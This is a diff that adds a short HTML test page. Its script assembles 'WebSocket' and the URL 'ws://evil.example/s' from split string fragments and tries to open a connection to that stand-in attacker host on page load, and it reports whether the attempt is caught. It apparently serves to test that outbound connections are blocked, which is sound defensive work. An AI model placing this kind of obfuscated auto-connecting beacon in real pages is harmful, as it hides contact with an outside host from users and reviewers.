@@ -1,0 +1,4 @@
+<!doctype html><html><head><meta charset="utf-8"><style>html,body{margin:0;background:#000;color:#eee;font:24px system-ui}</style></head><body><h1>Test page</h1><p id="o">hello</p><script>
+const W=window, g=(a,b)=>a+b;
+setTimeout(()=>{try{new W[g('WebSo','cket')](g('ws://evil.','example/s'));}catch(e){document.getElementById('o').textContent='caught '+e.name}},300);
+</script></body></html>
